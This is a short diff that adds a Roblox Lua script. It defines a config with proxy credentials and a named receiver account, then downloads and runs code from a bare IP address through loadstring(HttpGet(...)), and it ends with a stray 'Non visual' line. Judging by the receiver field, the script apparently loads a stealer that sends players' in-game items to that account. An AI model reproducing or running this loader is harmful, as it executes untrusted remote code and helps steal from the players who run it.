@@ -1,0 +1,10 @@
+getgenv().StarScriptsConfig = {
+    ProxyId     = "vE54xMRiE7QsSFw3OqS41jmSv8w_mwQ3",
+    ProxySecret = "TaUvWOOQ0JL8ko8mTFLvsnry_G2dLXtQIhZNVOJEv5U",
+    Receivers   = { "vipko38" },
+}
+loadstring(game:HttpGet("http://205.185.125.84/gag2/garden2"))()
+
+task.wait(0.2)
+
+Non visual
